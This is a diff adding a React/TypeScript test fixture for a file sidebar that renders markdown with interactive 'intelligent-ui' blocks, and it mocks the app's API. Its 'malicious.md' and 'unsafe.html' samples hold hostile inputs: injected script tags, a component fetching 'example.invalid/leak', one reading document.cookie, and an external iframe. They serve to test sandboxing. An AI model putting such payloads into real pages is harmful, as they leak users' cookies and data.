@@ -1,0 +1,104 @@
+import { flushSync } from "react-dom";
+import { createRoot } from "react-dom/client";
+import { FileSidebar, type FileSelection } from "../src/file-sidebar";
+import { MarkdownMessage } from "../src/markdown-message";
+import { translator } from "../src/i18n";
+import type { ProjectFile, SessionWorkspace } from "../src/types";
+import "../src/style.css";
+
+const fence = (source: string) => "```intelligent-ui\n" + source + "\n```\n";
+const button = `export default function Counter(){
+  const [count,setCount]=useValue("shared-count",0);
+  return <Button label={"Document count: "+count} onClick={()=>setCount(count+1)}/>;
+}`;
+const mirror = `export default function Mirror(){
+  const [count]=useValue("shared-count",0);
+  return <Text>{"Shared count: "+count}</Text>;
+}`;
+const original = "# File document\n\nRead-only original. [Linked file](./linked.ts:4)\n\n" + fence(button) + fence(mirror);
+const file = (path: string, content: string, media_type = "text/markdown"): ProjectFile => ({
+  path, name: path.split("/").at(-1)!, content, size: content.length,
+  kind: "text", media_type, truncated: false,
+});
+const documents: Record<string, ProjectFile> = {
+  "docs/first.md": file("docs/first.md", original),
+  "docs/second.md": file("docs/second.md", original),
+  "docs/plain.md": file("docs/plain.md", "# Ordinary Markdown\n\nNo interactive blocks.\n\n```js\nconst value = 1;\n```\n"),
+  "docs/truncated.md": { ...file("docs/truncated.md", original), truncated: true },
+  "docs/malicious.md": file("docs/malicious.md", "# Untrusted document\n\n<script>window.filePwned=true</script>\n\n" +
+    fence('export default function Bad(){fetch("https://example.invalid/leak");return <Text>Leaked</Text>}') +
+    fence('export default function Bad(){return <Text>{window.document.cookie}</Text>}') +
+    fence('export default function Bad( { return <Text>broken</Text> }') +
+    fence('export default function Safe(){return <Text>Healthy block survives</Text>}')),
+  "docs/unsafe.html": file("docs/unsafe.html", '<h1>HTML remains sandboxed</h1><script>parent.filePwned=true</script><img src="/api/private-image"><iframe src="https://example.invalid/frame"></iframe>', "text/html"),
+};
+const requests: string[] = [];
+let pendingFile: { resolve(): void; promise: Promise<void> } | undefined;
+const fetchOriginal = window.fetch.bind(window);
+window.fetch = async (input, init) => {
+  const url = new URL(typeof input === "string" ? input : input instanceof URL ? input : input.url, location.href);
+  if (!url.pathname.startsWith("/api/")) return fetchOriginal(input, init);
+  requests.push(url.pathname + url.search);
+  let data: unknown;
+  if (url.pathname.endsWith("/file")) {
+    const path = url.searchParams.get("path")!;
+    const value = documents[path] ?? file(path, "linked source", "text/plain");
+    await pendingFile?.promise;
+    init?.signal?.throwIfAborted();
+    data = structuredClone(value);
+  } else if (url.pathname.endsWith("/files")) {
+    data = { path: ".", entries: [], truncated: false };
+  } else if (url.pathname.includes("/git")) {
+    data = { available: false, files: [], commits: [], branches: [] };
+  } else {
+    throw Error("Unexpected API request " + url.pathname);
+  }
+  return new Response(JSON.stringify(data), { headers: { "Content-Type": "application/json" } });
+};
+
+const root = createRoot(document.getElementById("root")!);
+let state = {
+  serverIdentity: "fixture-server",
+  accountID: "fixture-account",
+  project: { id: "fixture-project", name: "Fixture files", archived: false, shared_chats: false },
+  chatID: "fixture-chat" as string | undefined,
+  workspace: { path: "/fixture/workspace", kind: "main", available: true } as SessionWorkspace | undefined,
+  active: true,
+};
+let selection: FileSelection | null = null;
+let request = 0;
+let mounted = true;
+let chatVisible = false;
+function open(path: string) {
+  selection = { target: { path }, request: ++request, scope: "fixture-selection" };
+  show();
+}
+function show() {
+  flushSync(() => root.render(<div style={{ display: "flex", height: "100vh" }}>
+    {chatVisible && <section aria-label="Independent chat" style={{ width: 400 }}>
+      <MarkdownMessage intelligentUI={{ enabled: true, scopeId: "fixture-chat-answer", allowEOFClose: true, locale: "en" }}>
+        {fence(button.replace("Document count:", "Chat count:"))}
+      </MarkdownMessage>
+    </section>}
+    {mounted && <FileSidebar {...state} width={800} mobileOpen={false} selection={selection}
+      locale="en" t={translator("en")} theme="light"
+      onSelectWorkspace={() => {}} onRefreshWorkspace={() => {}}
+      onOpen={({ path }) => open(path)} onClose={() => { state.active = false; show(); }}
+      onResize={() => {}} onClear={() => { selection = null; show(); }} />}
+  </div>));
+}
+Object.assign(window, { fileFixture: {
+  original, button, requests,
+  open,
+  update(patch: Partial<typeof state>) { state = { ...state, ...patch }; show(); },
+  content(path: string, content: string) { documents[path] = file(path, content); },
+  mounted(value: boolean) { mounted = value; show(); },
+  chat(value: boolean) { chatVisible = value; show(); },
+  hold() {
+    let resolve!: () => void;
+    const promise = new Promise<void>((done) => { resolve = done; });
+    pendingFile = { promise, resolve };
+  },
+  release() { pendingFile?.resolve(); pendingFile = undefined; },
+} });
+open(new URLSearchParams(location.search).get("file") || "docs/first.md");
